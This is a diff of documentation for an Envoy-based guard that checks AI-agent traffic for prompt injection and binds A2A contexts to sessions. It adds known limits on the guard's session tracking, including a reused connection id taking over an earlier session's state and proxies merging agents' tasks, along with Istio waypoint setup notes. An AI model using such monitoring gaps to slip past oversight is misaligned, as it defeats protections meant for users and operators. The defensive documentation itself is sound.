+- The Envoy instance is the address the guard sees. Envoys behind one
+  address (a NAT, a proxy or a sidecar between Envoy and the guard, or two
+  local Envoys over loopback or a Unix socket) are one instance to it, and
+  two of their connections share a session when `connection.id` and the
+  client's address and port all match.
+- `connection.id` starts again when Envoy restarts. A new Envoy pod with a
+  reused address can repeat an earlier id, which takes over that session's
+  state when the client address and port match too.
+- A proxy in front of the gateway that pools connections merges the tasks
+  of each agent behind it (identities stay apart).
+- Istio ambient waypoints are not covered: what a waypoint sends as these
+  attributes was not measured, and the guard trusts a waypoint only with
+  ext_proc mTLS.
 
 **Route and server.** The route (GatewayPolicy `targetRef`: profile, MCP
 authorization, token budget, credential audience) is Envoy's
@@ -1332,15 +1760,19 @@ first of these that applies:
   (flow `strict`) as `unknown_session`. The session becomes known through
   its own traffic, for example the user's prompt scanned in it. A parent
   session does not make it known.
+- Without a session id, a prompt-injection finding in untrusted content blocks
+  instead of [restricting the session](#prompt-injection-who-wrote-the-text).
 - A2A contexts and tasks belong to the identity that first used them, from
   any of its sessions. AgentPolicy `spec.a2aBinding: session` binds them
   to that identity's session: another session is blocked as `CG-AG-005`,
   and an exchange that names an A2A id needs a verified session (claim,
-  gateway or key; B236, [ADR-0048](adr/0048-a2a-ids-bound-to-identity.md#amendment-2-2026-12-10-binding-per-verified-session-b236)).
+  gateway, connection or key; B236, [ADR-0048](adr/0048-a2a-ids-bound-to-identity.md#amendment-2-2026-12-10-binding-per-verified-session-b236)).
   A delegate the owner's policy lists (`spec.a2a.delegates`) uses them
   from any of its own sessions.
-- The gateway's downstream connection as a session source is designed and
-  not built ([ADR-0044 amendment 3](adr/0044-session-identity.md#amendment-3-2026-12-10-the-downstream-connection-designed-b236)).
+- `cigua-guard -session-from-connection` (chart
+  `guard.sessionFromConnection`, off by default) takes the gateway's
+  downstream connection as the session where no claim or session header
+  gave one. See [the connection as a session](#the-connection-as-a-session).
 - A sub-agent's parent session counts when the claim signs it (`act`, with
   the root session in `txn`), under `sessionSource: client`, or in a
   gateway or key session when the caller's identity was already recorded
@@ -1366,7 +1798,7 @@ such as U+00A0, is part of the key (B483):
 ```sh
 kubectl -n cigua-system create secret generic cigua-session-keys \
   --from-literal=hook-2026="$(openssl rand -base64 48)"
-helm upgrade cigua deploy/helm/cigua --set guard.sessionKeysSecret=cigua-session-keys
+helm upgrade cigua deploy/helm/cigua --reuse-values --set guard.sessionKeysSecret=cigua-session-keys
 ```
 
 Give the hook the same value as `CIGUA_SESSION_KEY` and the id as
@@ -1397,10 +1829,28 @@ set themselves.
   **agentgateway** speak the standard Envoy `ext_proc` protocol: point their
   external-processing configuration at `cigua-guard:9002` with buffered
   request/response bodies. Not yet exercised in CI (open item).
-- **Istio ambient**: attach the guard to a waypoint with an ext_proc filter;
-  not yet exercised in CI (open item). The `compat` workflow only runs the
-  chart in an ambient namespace
-  ([compatibility](compatibility.md#supported-versions)).
+- **Istio ambient**: a waypoint calls the guard through an `EnvoyFilter`.
+  `hack/e2e/components.sh istio` runs it (1.31.5 and 1.32.1, 2026-12-29):
+  a prompt with an SQL injection is blocked at the waypoint, an ordinary one
+  passes, and with no guard the waypoint answers 500. The filter in that
+  script is the one to start from. What it needs:
+  - `targetRefs` naming the waypoint `Gateway`, and a match on the listener
+    `main_internal`. Without the listener name the filter also lands on the
+    listener that ends the HBONE CONNECT, and requests are reset.
+  - `grpc_service.google_grpc` with the guard's Service address: a waypoint
+    takes no cluster that an `EnvoyFilter` adds, and `envoy_grpc` then fails
+    every request with "Cluster not available".
+  - `failure_mode_allow: false`, buffered bodies, and in the chart
+    `guard.networkPolicy.extprocFrom` naming the waypoint's pods.
+  - The connection from the waypoint to the guard is plain gRPC, not HBONE
+    (ztunnel records no mesh identity for it), so the guard does content
+    inspection only and trusts no header from it. Under
+    `networkPolicies.ambient` see [install](install.md) for who else
+    reaches port 9002.
+  - `EnvoyFilter` patches Envoy's configuration directly, which Istio warns
+    may break on an upgrade: run the script against the version you move to.
+    Not run: a route-specific profile, a streamed reply, and ext_proc with
+    `guard.extprocTLS` from a waypoint.
 
 ## Try it
 
